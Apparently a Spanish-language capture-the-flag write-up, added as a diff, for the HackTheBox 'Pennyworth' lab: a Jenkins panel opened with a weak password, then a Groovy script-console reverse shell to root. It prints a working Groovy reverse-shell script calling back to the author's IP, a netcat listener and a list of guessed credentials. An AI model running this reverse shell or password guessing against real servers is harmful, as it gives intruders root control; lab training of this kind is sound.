@@ -1,0 +1,246 @@
+---
+titulo: "Pennyworth"
+plataforma: HackTheBox
+dificultad: Muy fácil
+so: Linux
+fecha: 2026-12-03
+tecnicas:
+  - Escaneo de puertos
+  - Jenkins
+  - Contraseñas débiles
+  - Shell inversa
+resumen: "Máquina Linux con un Jenkins en el puerto 8080 cuyo panel se abre con la contraseña débil root:password. Desde su consola de scripts Groovy, que se ejecuta como root, se lanza una shell inversa y la flag está en el home de root."
+serie:
+  nombre: Starting Point
+  tier: 1
+borrador: false
+---
+
+Máquina del Tier 1 de Starting Point. Las preguntas guiadas (tasks) de HackTheBox aparecen plegadas en la
+sección donde se responden: intenta contestarlas antes de abrirlas.
+
+<Ruta
+  titulo="Camino seguido en Pennyworth, de la conexión a la flag"
+  pasos={[
+    { titulo: 'nmap -sV -p 8080', detalle: '8080/tcp abierto: Jetty 9.4.39.v20210325 (un Jenkins)' },
+    { titulo: 'root / password', detalle: 'Contraseña débil que abre el panel de Jenkins' },
+    { titulo: 'Consola de scripts /script', detalle: 'Ejecuta código Groovy en el servidor' },
+    { titulo: 'nc -lvnp 8000', detalle: 'Escucha para recibir la conexión de vuelta' },
+    { titulo: 'Shell inversa Groovy', detalle: 'El servidor se conecta de vuelta como root: la flag', meta: true },
+  ]}
+/>
+
+> La IP `10.129.171.14` es la que tenía la máquina en mi sesión; a ti te saldrá otra. También uso mi IP de
+> VPN `10.10.15.69`: la tuya será distinta.
+
+## Reconocimiento
+
+Las dos primeras tasks son de teoría y no dependen de la máquina, así que las contesto de entrada:
+
+<Pista titulo="Tarea 1 · ¿Qué significa el acrónimo CVE?">
+  **Common Vulnerabilities and Exposures** (vulnerabilidades y exposiciones comunes). Es el sistema de
+  identificadores públicos (`CVE-AÑO-NÚMERO`) de las vulnerabilidades conocidas.
+</Pista>
+
+<Pista titulo="Tarea 2 · ¿Qué significan las tres letras de CIA, en referencia a la tríada CIA de la ciberseguridad?">
+  **confidentiality, integrity, availability** (confidencialidad, integridad y disponibilidad), los tres
+  principios que la seguridad de la información busca proteger.
+</Pista>
+
+Antes de nada compruebo que llega la conexión con la máquina:
+
+<Cmd c="ping 10.129.171.14" notas={{ "10.129.171.14": "IP de la máquina objetivo." }} />
+
+Lo detengo con `Ctrl+C` y muestra el resumen:
+
+```text
+64 bytes from 10.129.171.14: icmp_seq=1 ttl=63 time=7.57 ms
+64 bytes from 10.129.171.14: icmp_seq=2 ttl=63 time=7.46 ms
+64 bytes from 10.129.171.14: icmp_seq=3 ttl=63 time=7.53 ms
+^C
+--- 10.129.171.14 ping statistics ---
+3 packets transmitted, 3 received, 0% packet loss, time 2003ms
+```
+
+Los 3 paquetes enviados se reciben: la máquina responde.
+
+### El puerto 8080
+
+La task 3 pregunta directamente por el servicio del puerto 8080, así que escaneo solo ese puerto y pido la
+versión:
+
+<Cmd c="nmap -sV -p 8080 10.129.171.14" notas={{ "8080": "Puerto que se escanea.", "10.129.171.14": "IP de la máquina objetivo." }} />
+
+```text
+PORT     STATE SERVICE VERSION
+8080/tcp open  http    Jetty 9.4.39.v20210325
+```
+
+El puerto 8080 está abierto y detrás hay un servidor web **Jetty 9.4.39.v20210325**. Jetty es el servidor
+sobre el que corren muchas aplicaciones Java; es una pista de que ahí hay una aplicación, no solo un servidor
+estático.
+
+<Pista titulo="Tarea 3 · ¿Cuál es la versión del servicio que corre en el puerto 8080?">
+  **Jetty 9.4.39.v20210325**.
+</Pista>
+
+## Enumeración
+
+Abro `http://10.129.171.14:8080/` en el navegador y no aparece una web cualquiera, sino el formulario de
+inicio de sesión de **Jenkins** («Welcome to Jenkins!»), la herramienta de integración continua. Jenkins
+muestra su versión en la esquina inferior derecha de la interfaz: **Jenkins 2.289.1**.
+
+<Pista titulo="Tarea 4 · ¿Qué versión de Jenkins corre en el objetivo?">
+  **Jenkins 2.289.1**.
+</Pista>
+
+## Acceso inicial
+
+### Entrar en el panel con una contraseña débil
+
+Jenkins no trae un usuario por defecto fijo, así que pruebo a mano combinaciones habituales de usuario y
+contraseña en el formulario de inicio de sesión:
+
+```text
+admin:password
+admin:admin
+root:root
+root:password
+admin:admin1
+admin:password1
+root:password1
+```
+
+La que funciona es **root:password**: con el usuario `root` y la contraseña `password` entro en el panel de
+Jenkins. No es una credencial de fábrica, sino una contraseña de las más comunes que alguien dejó puesta.
+
+### La consola de scripts de Groovy
+
+Jenkins incluye una **consola de scripts** en la ruta `/script` (`http://10.129.171.14:8080/script`) que
+ejecuta código **Groovy** directamente en el servidor. Groovy es un lenguaje que corre sobre la máquina
+virtual de Java, y desde esa consola el código se ejecuta con los permisos del propio Jenkins, así que es la
+vía directa para ejecutar comandos en la máquina.
+
+<Pista titulo="Tarea 5 · ¿Qué tipo de script se acepta como entrada en la consola de scripts de Jenkins?">
+  **Groovy**.
+</Pista>
+
+<Pista titulo="Tarea 6 · ¿Cuál es la ruta de la consola de scripts de Jenkins?">
+  **/script**.
+</Pista>
+
+### Preparar la shell inversa
+
+Para recibir la conexión necesito mi propia IP de VPN (la de la interfaz `tun0`). La saco con `ip a`,
+filtrando esa interfaz:
+
+<Cmd
+  c="ip a | grep tun0"
+  notas={{
+    "a": "Objeto \"address\": muestra las direcciones de todas las interfaces.",
+    "tun0": "Interfaz del túnel de la VPN de HackTheBox; su dirección es la IP con la que me ve la máquina.",
+  }}
+/>
+
+```text
+4: tun0: <POINTOPOINT,MULTICAST,NOARP,UP,LOWER_UP> mtu 1500 qdisc fq_codel state UNKNOWN group default qlen 500
+    inet 10.10.15.69/23 scope global tun0
+```
+
+Mi IP de VPN es **10.10.15.69**. La task 7 pregunta, de paso, por otra orden que haga lo mismo que `ip a`:
+
+<Pista titulo="Tarea 7 · ¿Qué comando distinto de ip a podríamos usar para mostrar la información de las interfaces de red en Linux?">
+  **ifconfig**, el comando clásico para ver y configurar las interfaces (del paquete net-tools).
+</Pista>
+
+Ahora pongo netcat a la escucha en el puerto 8000 para recibir la conexión que lanzará el servidor:
+
+<Cmd c="nc -lvnp 8000" notas={{ "8000": "Puerto en el que escucho la conexión de vuelta." }} />
+
+Las tasks 8 y 9 preguntan por dos conceptos de este paso. El modo UDP de netcat (aquí no se usa, la escucha
+es TCP) y el nombre de esta técnica:
+
+<Pista titulo="Tarea 8 · ¿Qué opción deberíamos usar con netcat para que use el transporte UDP?">
+  **-u**. (En este caso la escucha es TCP, que es el modo por defecto.)
+</Pista>
+
+<Pista titulo="Tarea 9 · ¿Cómo se llama hacer que un host objetivo inicie una conexión de vuelta hacia el atacante y acepte y ejecute comandos?">
+  **reverse shell** (shell inversa).
+</Pista>
+
+### Lanzar la shell inversa desde Groovy
+
+Con el oyente preparado, en la consola de scripts `/script` ejecuto un script Groovy que lanza `/bin/bash` y
+redirige su entrada y su salida a un socket que se conecta a mi IP y mi puerto:
+
+```groovy
+String host="10.10.15.69";
+int port=8000;
+String cmd="/bin/bash";
+Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();
+Socket s=new Socket(host,port);
+InputStream pi=p.getInputStream(),pe=p.getErrorStream(),si=s.getInputStream();
+OutputStream po=p.getOutputStream(),so=s.getOutputStream();
+while(!s.isClosed()){
+  while(pi.available()>0)so.write(pi.read());
+  while(pe.available()>0)so.write(pe.read());
+  while(si.available()>0)po.write(si.read());
+  so.flush();po.flush();
+  Thread.sleep(50);
+  try {p.exitValue();break;}catch (Exception e){}
+};
+p.destroy();s.close();
+```
+
+En cuanto se ejecuta, netcat recibe la conexión y tengo una shell en la máquina. Compruebo quién soy:
+
+```text
+Listening on 0.0.0.0 8000
+Connection received on 10.129.171.14 51664
+whoami
+root
+id
+uid=0(root) gid=0(root) groups=0(root)
+```
+
+**Soy root directamente.** El proceso de Jenkins corría como root, así que la consola de scripts también, y
+la shell que me devuelve hereda esos privilegios.
+
+### La flag
+
+La flag está en el home de root, así que basta con leerla:
+
+```text
+cd /root
+ls
+flag.txt
+snap
+cat flag.txt
+```
+
+La flag no se publica: la tienes que conseguir tú.
+
+<Pista titulo="Flag · Envía la flag que está en el home de root">
+  Está en `/root/flag.txt`. Con la shell que devuelve el script, `cat /root/flag.txt` la muestra.
+</Pista>
+
+## Escalada de privilegios
+
+No hace falta. El servicio de Jenkins ya corría como root, así que la shell inversa que se obtiene desde su
+consola de scripts entra directamente como root. No hay un segundo paso de escalada.
+
+## Lecciones aprendidas
+
+- **Qué fallé:** me costó montar el oyente de netcat. Escribí varias veces las opciones en un orden que la
+  herramienta no entiende (`nc -lvpn 8000`) y solo me devolvía el mensaje de uso, hasta que di con el orden
+  correcto `nc -lvnp 8000`. Antes de eso probé una shell inversa de Python desde mi propia máquina
+  (`python3 -c '...connect...'`), que se conectaba hacia fuera en lugar de escuchar y fallaba con
+  `Connection refused`: el que se tiene que conectar de vuelta es el servidor, no yo.
+- **Lo que enseña la máquina:** un panel de administración con una contraseña común es tan peligroso como uno
+  sin contraseña. Y la consola de scripts de Jenkins (`/script`) es ejecución de código directa en el
+  servidor: si además el servicio corre como root, entrar en el panel equivale a ser root en la máquina.
+- **Qué haré la próxima vez:** fijar bien el orden de las opciones de netcat (`-lvnp` para escuchar, verbose,
+  sin DNS y con puerto) antes de lanzarlo, y tener claro que en una shell inversa el oyente va en mi máquina
+  y es el objetivo quien se conecta.
+
+{/* Redactado por Claude a partir de tus apuntes; revisa sobre todo las frases de "Lecciones aprendidas". */}
